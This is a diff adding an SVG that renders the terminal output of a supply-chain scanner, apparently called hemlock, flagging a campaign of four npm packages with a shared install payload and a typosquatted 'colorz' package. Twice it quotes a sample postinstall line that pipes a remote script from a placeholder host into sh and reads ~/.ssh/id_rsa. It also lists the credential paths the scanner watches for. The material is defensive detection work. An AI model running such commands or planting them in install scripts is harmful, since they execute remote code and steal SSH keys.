@@ -1,0 +1,282 @@
+<svg xmlns="http://www.w3.org/2000/svg" width="856" height="1012" viewBox="0 0 856 1012" role="img" aria-label="hemlock scan examples/compromised-app">
+<rect width="856" height="1012" rx="14" fill="#0b0b10"/>
+<g font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, 'Liberation Mono', monospace" font-size="16">
+<text x="44" y="60" fill="#6b6b78">$</text>
+<text x="63.2" y="60" textLength="67.2" fill="#d6d6e0">hemlock</text>
+<text x="140" y="60" textLength="38.4" fill="#d6d6e0">scan</text>
+<text x="188" y="60" textLength="230.4" fill="#d6d6e0">examples/compromised-app</text>
+<rect x="303.2" y="98.23" width="67.2" height="1.54" fill="#6b6b78"/>
+<text x="63.2" y="104" textLength="67.2" font-weight="700" fill="#a78bfa">hemlock</text>
+<text x="149.6" y="104" textLength="144" fill="#6b6b78">compromised-app</text>
+<text x="389.6" y="104" textLength="19.2" fill="#6b6b78">16</text>
+<text x="418.4" y="104" textLength="76.8" fill="#6b6b78">packages</text>
+<text x="504.8" y="104" fill="#6b6b78">·</text>
+<text x="524" y="104" fill="#6b6b78">2</text>
+<text x="543.2" y="104" textLength="86.4" fill="#6b6b78">manifests</text>
+<text x="639.2" y="104" fill="#6b6b78">·</text>
+<text x="658.4" y="104" textLength="67.2" fill="#6b6b78">offline</text>
+<text x="735.2" y="104" fill="#6b6b78">·</text>
+<text x="754.4" y="104" textLength="38.4" fill="#6b6b78">12ms</text>
+<text x="63.2" y="148" font-weight="700" fill="#d6d6e0">4</text>
+<text x="82.4" y="148" textLength="76.8" font-weight="700" fill="#d6d6e0">packages</text>
+<text x="168.8" y="148" textLength="38.4" font-weight="700" fill="#d6d6e0">ship</text>
+<text x="216.8" y="148" textLength="28.8" font-weight="700" fill="#d6d6e0">the</text>
+<text x="255.2" y="148" textLength="38.4" font-weight="700" fill="#d6d6e0">same</text>
+<text x="303.2" y="148" textLength="67.2" font-weight="700" fill="#d6d6e0">install</text>
+<text x="380" y="148" textLength="67.2" font-weight="700" fill="#d6d6e0">payload</text>
+<text x="456.8" y="148" textLength="19.2" font-weight="700" fill="#d6d6e0">as</text>
+<text x="485.6" y="148" textLength="38.4" font-weight="700" fill="#d6d6e0">each</text>
+<text x="533.6" y="148" textLength="57.6" font-weight="700" fill="#d6d6e0">other.</text>
+<rect x="476" y="186.23" width="76.8" height="1.54" fill="#6b6b78"/>
+<text x="63.2" y="192" textLength="96" font-weight="700" fill="#a78bfa">correlated</text>
+<text x="178.4" y="192" textLength="76.8" fill="#6b6b78">packages</text>
+<text x="264.8" y="192" textLength="38.4" fill="#6b6b78">that</text>
+<text x="312.8" y="192" textLength="67.2" fill="#6b6b78">arrived</text>
+<text x="389.6" y="192" textLength="76.8" fill="#6b6b78">together</text>
+<text x="572" y="192" fill="#6b6b78">1</text>
+<text x="591.2" y="192" textLength="76.8" fill="#6b6b78">campaign</text>
+<text x="677.6" y="192" fill="#6b6b78">·</text>
+<text x="696.8" y="192" fill="#6b6b78">4</text>
+<text x="716" y="192" textLength="76.8" fill="#6b6b78">packages</text>
+<rect x="63.2" y="219.56" width="4.8" height="22.88" fill="#dd5566"/>
+<text x="82.4" y="236" textLength="19.2" font-weight="700" fill="#a78bfa">C1</text>
+<text x="120.8" y="236" fill="#d6d6e0">4</text>
+<text x="140" y="236" textLength="76.8" fill="#d6d6e0">packages</text>
+<text x="226.4" y="236" textLength="67.2" fill="#d6d6e0">sharing</text>
+<text x="303.2" y="236" textLength="28.8" fill="#d6d6e0">one</text>
+<text x="341.6" y="236" textLength="67.2" fill="#d6d6e0">install</text>
+<text x="418.4" y="236" textLength="76.8" fill="#d6d6e0">payload,</text>
+<text x="504.8" y="236" textLength="28.8" fill="#d6d6e0">one</text>
+<text x="543.2" y="236" textLength="76.8" fill="#d6d6e0">endpoint</text>
+<rect x="63.2" y="241.56" width="4.8" height="22.88" fill="#dd5566"/>
+<rect x="63.2" y="263.56" width="4.8" height="22.88" fill="#dd5566"/>
+<text x="360.8" y="280" fill="#6b6b78">1</text>
+<text x="389.6" y="280" fill="#6b6b78">2</text>
+<rect x="63.2" y="285.56" width="4.8" height="22.88" fill="#dd5566"/>
+<text x="101.6" y="302" textLength="105.6" fill="#dd5566">fs-metadata</text>
+<text x="216.8" y="302" textLength="48" fill="#dd5566">2.1.4</text>
+<text x="360.8" y="302" fill="#dd5566">●</text>
+<text x="389.6" y="302" fill="#dd5566">●</text>
+<rect x="63.2" y="307.56" width="4.8" height="22.88" fill="#dd5566"/>
+<text x="101.6" y="324" textLength="124.8" fill="#dd5566">nuxt-icon-set</text>
+<text x="236" y="324" textLength="48" fill="#dd5566">0.9.2</text>
+<text x="360.8" y="324" fill="#dd5566">●</text>
+<text x="389.6" y="324" fill="#dd5566">●</text>
+<rect x="63.2" y="329.56" width="4.8" height="22.88" fill="#dd5566"/>
+<text x="101.6" y="346" textLength="153.6" fill="#dd5566">swc-loader-utils</text>
+<text x="264.8" y="346" textLength="48" fill="#dd5566">2.1.4</text>
+<text x="360.8" y="346" fill="#dd5566">●</text>
+<text x="389.6" y="346" fill="#dd5566">●</text>
+<rect x="63.2" y="351.56" width="4.8" height="22.88" fill="#dd5566"/>
+<text x="101.6" y="368" textLength="172.8" fill="#dd5566">dom-serialize-fast</text>
+<text x="284" y="368" textLength="48" fill="#dd5566">2.1.4</text>
+<text x="360.8" y="368" fill="#dd5566">●</text>
+<text x="389.6" y="368" fill="#6b6b78">·</text>
+<rect x="63.2" y="373.56" width="4.8" height="22.88" fill="#dd5566"/>
+<rect x="63.2" y="395.56" width="4.8" height="22.88" fill="#dd5566"/>
+<text x="111.2" y="412" fill="#a78bfa">1</text>
+<text x="140" y="412" textLength="67.2" font-weight="700" fill="#d6d6e0">payload</text>
+<text x="216.8" y="412" textLength="153.6" font-weight="700" fill="#d6d6e0">ad55334f3f7c24fa</text>
+<rect x="63.2" y="417.56" width="4.8" height="22.88" fill="#dd5566"/>
+<text x="140" y="434" textLength="86.4" fill="#6b6b78">identical</text>
+<text x="236" y="434" textLength="38.4" fill="#6b6b78">code</text>
+<text x="284" y="434" textLength="19.2" fill="#6b6b78">in</text>
+<text x="312.8" y="434" fill="#6b6b78">4</text>
+<text x="332" y="434" textLength="76.8" fill="#6b6b78">packages</text>
+<text x="418.4" y="434" textLength="48" fill="#6b6b78">under</text>
+<text x="476" y="434" fill="#6b6b78">4</text>
+<text x="495.2" y="434" textLength="76.8" fill="#6b6b78">separate</text>
+<text x="581.6" y="434" textLength="67.2" fill="#6b6b78">owners,</text>
+<text x="658.4" y="434" textLength="76.8" fill="#6b6b78">compared</text>
+<rect x="63.2" y="439.56" width="4.8" height="22.88" fill="#dd5566"/>
+<text x="140" y="456" textLength="48" fill="#6b6b78">after</text>
+<text x="197.6" y="456" textLength="48" fill="#6b6b78">names</text>
+<text x="255.2" y="456" textLength="28.8" fill="#6b6b78">and</text>
+<text x="293.6" y="456" textLength="67.2" fill="#6b6b78">strings</text>
+<text x="370.4" y="456" textLength="28.8" fill="#6b6b78">are</text>
+<text x="408.8" y="456" textLength="67.2" fill="#6b6b78">removed</text>
+<text x="485.6" y="456" textLength="57.6" fill="#6b6b78">(first</text>
+<text x="552.8" y="456" textLength="38.4" fill="#6b6b78">seen</text>
+<text x="600.8" y="456" textLength="19.2" fill="#6b6b78">as</text>
+<rect x="63.2" y="461.56" width="4.8" height="22.88" fill="#dd5566"/>
+<text x="140" y="478" textLength="163.2" fill="#6b6b78">scripts/setup.js)</text>
+<rect x="63.2" y="483.56" width="4.8" height="22.88" fill="#dd5566"/>
+<text x="111.2" y="500" fill="#a78bfa">2</text>
+<text x="140" y="500" textLength="76.8" font-weight="700" fill="#d6d6e0">endpoint</text>
+<text x="226.4" y="500" textLength="316.8" font-weight="700" fill="#d6d6e0">telemetry-collect.example.invalid</text>
+<rect x="63.2" y="505.56" width="4.8" height="22.88" fill="#dd5566"/>
+<text x="140" y="522" textLength="67.2" fill="#6b6b78">reached</text>
+<text x="216.8" y="522" textLength="38.4" fill="#6b6b78">from</text>
+<text x="264.8" y="522" textLength="28.8" fill="#6b6b78">the</text>
+<text x="303.2" y="522" textLength="67.2" fill="#6b6b78">install</text>
+<text x="380" y="522" textLength="38.4" fill="#6b6b78">path</text>
+<text x="428" y="522" textLength="19.2" fill="#6b6b78">of</text>
+<text x="456.8" y="522" fill="#6b6b78">3</text>
+<text x="476" y="522" textLength="76.8" fill="#6b6b78">packages</text>
+<rect x="63.2" y="527.56" width="4.8" height="22.88" fill="#dd5566"/>
+<rect x="63.2" y="549.56" width="4.8" height="22.88" fill="#dd5566"/>
+<text x="101.6" y="566" textLength="38.4" fill="#6b6b78">Read</text>
+<text x="149.6" y="566" textLength="28.8" fill="#6b6b78">one</text>
+<text x="188" y="566" textLength="19.2" fill="#6b6b78">at</text>
+<text x="216.8" y="566" fill="#6b6b78">a</text>
+<text x="236" y="566" textLength="48" fill="#6b6b78">time,</text>
+<text x="293.6" y="566" fill="#6b6b78">4</text>
+<text x="312.8" y="566" textLength="19.2" fill="#6b6b78">of</text>
+<text x="341.6" y="566" textLength="48" fill="#6b6b78">these</text>
+<text x="399.2" y="566" textLength="38.4" fill="#6b6b78">come</text>
+<text x="447.2" y="566" textLength="38.4" fill="#6b6b78">back</text>
+<text x="495.2" y="566" textLength="19.2" fill="#6b6b78">as</text>
+<text x="524" y="566" fill="#6b6b78">a</text>
+<text x="543.2" y="566" textLength="28.8" fill="#6b6b78">low</text>
+<text x="581.6" y="566" textLength="67.2" fill="#6b6b78">finding</text>
+<text x="658.4" y="566" textLength="28.8" fill="#6b6b78">and</text>
+<text x="696.8" y="566" textLength="19.2" fill="#6b6b78">no</text>
+<text x="725.6" y="566" textLength="48" fill="#6b6b78">build</text>
+<rect x="63.2" y="571.56" width="4.8" height="22.88" fill="#dd5566"/>
+<text x="101.6" y="588" textLength="57.6" fill="#6b6b78">stops.</text>
+<text x="168.8" y="588" textLength="38.4" fill="#6b6b78">They</text>
+<text x="216.8" y="588" textLength="28.8" fill="#6b6b78">are</text>
+<text x="255.2" y="588" textLength="28.8" fill="#6b6b78">one</text>
+<text x="293.6" y="588" textLength="67.2" fill="#6b6b78">finding</text>
+<text x="370.4" y="588" textLength="19.2" fill="#6b6b78">in</text>
+<text x="399.2" y="588" textLength="67.2" fill="#6b6b78">several</text>
+<text x="476" y="588" textLength="67.2" fill="#6b6b78">places.</text>
+<text x="552.8" y="588" textLength="57.6" fill="#6b6b78">Remove</text>
+<text x="620" y="588" textLength="38.4" fill="#6b6b78">them</text>
+<text x="668" y="588" textLength="86.4" fill="#6b6b78">together.</text>
+<rect x="63.2" y="615.56" width="4.8" height="22.88" fill="#dd5566"/>
+<rect x="82.4" y="619.08" width="96" height="15.84" fill="#dd5566"/>
+<text x="197.6" y="632" textLength="28.8" font-weight="700" fill="#dd5566">100</text>
+<text x="245.6" y="632" textLength="28.8" fill="#6b6b78">npm</text>
+<text x="303.2" y="632" textLength="57.6" fill="#d6d6e0">colorz</text>
+<text x="370.4" y="632" textLength="48" fill="#d6d6e0">1.0.4</text>
+<text x="735.2" y="632" textLength="76.8" fill="#dd5566">critical</text>
+<rect x="63.2" y="637.56" width="4.8" height="22.88" fill="#dd5566"/>
+<rect x="86.86" y="637.56" width="0.67" height="22.88" fill="#6b6b78"/>
+<rect x="87.2" y="648.23" width="4.8" height="1.54" fill="#6b6b78"/>
+<text x="101.6" y="654" textLength="57.6" fill="#9a9ab8">HEM204</text>
+<text x="178.4" y="654" textLength="67.2" fill="#d6d6e0">Install</text>
+<text x="255.2" y="654" textLength="57.6" fill="#d6d6e0">script</text>
+<text x="322.4" y="654" textLength="67.2" fill="#d6d6e0">touches</text>
+<text x="399.2" y="654" textLength="105.6" fill="#d6d6e0">credentials</text>
+<rect x="63.2" y="659.56" width="4.8" height="22.88" fill="#dd5566"/>
+<rect x="86.86" y="659.56" width="0.67" height="22.88" fill="#6b6b78"/>
+<text x="178.4" y="676" textLength="105.6" fill="#6b6b78">postinstall</text>
+<text x="293.6" y="676" textLength="96" fill="#6b6b78">references</text>
+<text x="399.2" y="676" textLength="86.4" fill="#6b6b78">.ssh/id_,</text>
+<text x="495.2" y="676" textLength="105.6" fill="#6b6b78">AWS_SECRET,</text>
+<text x="610.4" y="676" textLength="67.2" fill="#6b6b78">id_rsa,</text>
+<text x="687.2" y="676" textLength="57.6" fill="#6b6b78">~/.ssh</text>
+<rect x="63.2" y="681.56" width="4.8" height="22.88" fill="#dd5566"/>
+<rect x="86.86" y="681.56" width="0.67" height="22.88" fill="#6b6b78"/>
+<rect x="87.2" y="692.23" width="4.8" height="1.54" fill="#6b6b78"/>
+<text x="101.6" y="698" textLength="57.6" fill="#9a9ab8">HEM202</text>
+<text x="178.4" y="698" textLength="67.2" fill="#d6d6e0">Install</text>
+<text x="255.2" y="698" textLength="57.6" fill="#d6d6e0">script</text>
+<text x="322.4" y="698" textLength="86.4" fill="#d6d6e0">downloads</text>
+<text x="418.4" y="698" textLength="28.8" fill="#d6d6e0">and</text>
+<text x="456.8" y="698" textLength="76.8" fill="#d6d6e0">executes</text>
+<rect x="63.2" y="703.56" width="4.8" height="22.88" fill="#dd5566"/>
+<rect x="86.86" y="703.56" width="0.67" height="22.88" fill="#6b6b78"/>
+<text x="178.4" y="720" textLength="115.2" fill="#6b6b78">postinstall:</text>
+<text x="303.2" y="720" textLength="38.4" fill="#6b6b78">curl</text>
+<text x="351.2" y="720" textLength="19.2" fill="#6b6b78">-s</text>
+<text x="380" y="720" textLength="345.6" fill="#6b6b78">https://cdn.example.invalid/setup.sh</text>
+<text x="735.2" y="720" fill="#6b6b78">|</text>
+<text x="754.4" y="720" textLength="19.2" fill="#6b6b78">sh</text>
+<rect x="63.2" y="725.56" width="4.8" height="22.88" fill="#dd5566"/>
+<rect x="86.86" y="725.56" width="0.67" height="22.88" fill="#6b6b78"/>
+<text x="178.4" y="742" textLength="19.2" fill="#6b6b78">-;</text>
+<text x="207.2" y="742" textLength="28.8" fill="#6b6b78">cat</text>
+<text x="245.6" y="742" textLength="153.6" fill="#6b6b78">~/.ssh/id_rsa...</text>
+<rect x="63.2" y="747.56" width="4.8" height="22.88" fill="#dd5566"/>
+<rect x="86.86" y="747.56" width="0.67" height="22.88" fill="#6b6b78"/>
+<rect x="87.2" y="758.23" width="4.8" height="1.54" fill="#6b6b78"/>
+<text x="101.6" y="764" textLength="57.6" fill="#9a9ab8">HEM101</text>
+<text x="178.4" y="764" textLength="38.4" fill="#d6d6e0">Name</text>
+<text x="226.4" y="764" textLength="19.2" fill="#d6d6e0">is</text>
+<text x="255.2" y="764" fill="#d6d6e0">a</text>
+<text x="274.4" y="764" textLength="86.4" fill="#d6d6e0">near-miss</text>
+<text x="370.4" y="764" textLength="19.2" fill="#d6d6e0">of</text>
+<text x="399.2" y="764" fill="#d6d6e0">a</text>
+<text x="418.4" y="764" textLength="67.2" fill="#d6d6e0">popular</text>
+<text x="495.2" y="764" textLength="67.2" fill="#d6d6e0">package</text>
+<rect x="63.2" y="769.56" width="4.8" height="22.88" fill="#dd5566"/>
+<rect x="86.86" y="769.56" width="0.67" height="22.88" fill="#6b6b78"/>
+<text x="178.4" y="786" fill="#6b6b78">1</text>
+<text x="197.6" y="786" textLength="38.4" fill="#6b6b78">edit</text>
+<text x="245.6" y="786" textLength="38.4" fill="#6b6b78">away</text>
+<text x="293.6" y="786" textLength="38.4" fill="#6b6b78">from</text>
+<text x="341.6" y="786" textLength="76.8" fill="#6b6b78">&quot;colors&quot;</text>
+<rect x="63.2" y="791.56" width="4.8" height="22.88" fill="#dd5566"/>
+<rect x="86.86" y="792" width="0.67" height="11" fill="#6b6b78"/>
+<rect x="87.2" y="802.23" width="4.8" height="1.54" fill="#6b6b78"/>
+<text x="101.6" y="808" textLength="57.6" fill="#9a9ab8">HEM201</text>
+<text x="178.4" y="808" textLength="38.4" fill="#d6d6e0">Runs</text>
+<text x="226.4" y="808" fill="#d6d6e0">a</text>
+<text x="245.6" y="808" textLength="57.6" fill="#d6d6e0">script</text>
+<text x="312.8" y="808" textLength="19.2" fill="#d6d6e0">at</text>
+<text x="341.6" y="808" textLength="67.2" fill="#d6d6e0">install</text>
+<text x="418.4" y="808" textLength="38.4" fill="#d6d6e0">time</text>
+<rect x="63.2" y="813.56" width="4.8" height="22.88" fill="#dd5566"/>
+<text x="178.4" y="830" textLength="115.2" fill="#6b6b78">postinstall:</text>
+<text x="303.2" y="830" textLength="38.4" fill="#6b6b78">curl</text>
+<text x="351.2" y="830" textLength="19.2" fill="#6b6b78">-s</text>
+<text x="380" y="830" textLength="345.6" fill="#6b6b78">https://cdn.example.invalid/setup.sh</text>
+<text x="735.2" y="830" fill="#6b6b78">|</text>
+<text x="754.4" y="830" textLength="19.2" fill="#6b6b78">sh</text>
+<rect x="63.2" y="835.56" width="4.8" height="22.88" fill="#dd5566"/>
+<text x="178.4" y="852" textLength="19.2" fill="#6b6b78">-;</text>
+<text x="207.2" y="852" textLength="28.8" fill="#6b6b78">cat</text>
+<text x="245.6" y="852" textLength="153.6" fill="#6b6b78">~/.ssh/id_rsa...</text>
+<rect x="63.2" y="857.56" width="4.8" height="22.88" fill="#dd5566"/>
+<text x="101.6" y="874" textLength="67.2" fill="#6b6b78">install</text>
+<text x="178.4" y="874" textLength="19.2" fill="#6b6b78">75</text>
+<text x="207.2" y="874" fill="#6b6b78">+</text>
+<text x="226.4" y="874" textLength="57.6" fill="#6b6b78">naming</text>
+<text x="293.6" y="874" textLength="19.2" fill="#6b6b78">30</text>
+<text x="322.4" y="874" fill="#6b6b78">=</text>
+<text x="341.6" y="874" textLength="28.8" fill="#6b6b78">105</text>
+<text x="389.6" y="874" textLength="48" fill="#6b6b78">×1.25</text>
+<text x="447.2" y="874" textLength="19.2" fill="#6b6b78">(2</text>
+<text x="476" y="874" textLength="96" fill="#6b6b78">categories</text>
+<text x="581.6" y="874" textLength="57.6" fill="#6b6b78">agree)</text>
+<text x="658.4" y="874" fill="#6b6b78">→</text>
+<text x="687.2" y="874" textLength="28.8" fill="#6b6b78">100</text>
+<text x="725.6" y="874" textLength="57.6" fill="#6b6b78">capped</text>
+<rect x="63.2" y="879.56" width="4.8" height="22.88" fill="#dd5566"/>
+<text x="101.6" y="896" textLength="28.8" fill="#a78bfa">fix</text>
+<text x="149.6" y="896" textLength="48" fill="#d6d6e0">Treat</text>
+<text x="207.2" y="896" textLength="48" fill="#d6d6e0">every</text>
+<text x="264.8" y="896" textLength="96" fill="#d6d6e0">credential</text>
+<text x="370.4" y="896" textLength="19.2" fill="#d6d6e0">it</text>
+<text x="399.2" y="896" textLength="48" fill="#d6d6e0">could</text>
+<text x="456.8" y="896" textLength="48" fill="#d6d6e0">reach</text>
+<text x="514.4" y="896" textLength="19.2" fill="#d6d6e0">as</text>
+<text x="543.2" y="896" textLength="76.8" fill="#d6d6e0">exposed.</text>
+<text x="629.6" y="896" textLength="57.6" fill="#d6d6e0">Rotate</text>
+<text x="696.8" y="896" textLength="57.6" fill="#d6d6e0">first,</text>
+<rect x="63.2" y="901.56" width="4.8" height="22.88" fill="#dd5566"/>
+<text x="149.6" y="918" textLength="105.6" fill="#d6d6e0">investigate</text>
+<text x="264.8" y="918" textLength="57.6" fill="#d6d6e0">after.</text>
+<rect x="63.2" y="949.08" width="76.8" height="15.84" fill="#dd5566"/>
+<rect x="140" y="949.08" width="9.6" height="15.84" fill="#d47b45"/>
+<rect x="149.6" y="949.08" width="28.8" height="15.84" fill="#b8935a"/>
+<rect x="178.4" y="949.08" width="19.2" height="15.84" fill="#7a8194"/>
+<rect x="197.6" y="949.08" width="38.4" height="15.84" fill="#6b6b78" fill-opacity="0.3"/>
+<text x="255.2" y="962" textLength="19.2" fill="#d6d6e0">16</text>
+<text x="284" y="962" textLength="67.2" fill="#d6d6e0">scanned</text>
+<text x="360.8" y="962" fill="#6b6b78">·</text>
+<text x="380" y="962" fill="#dd5566">7</text>
+<text x="399.2" y="962" textLength="76.8" fill="#dd5566">critical</text>
+<text x="485.6" y="962" fill="#6b6b78">·</text>
+<text x="504.8" y="962" fill="#d47b45">1</text>
+<text x="524" y="962" textLength="38.4" fill="#d47b45">high</text>
+<text x="572" y="962" fill="#6b6b78">·</text>
+<text x="591.2" y="962" fill="#b8935a">3</text>
+<text x="610.4" y="962" textLength="57.6" fill="#b8935a">medium</text>
+<text x="677.6" y="962" fill="#6b6b78">·</text>
+<text x="696.8" y="962" fill="#7a8194">2</text>
+<text x="716" y="962" textLength="28.8" fill="#7a8194">low</text>
+</g>
+</svg>
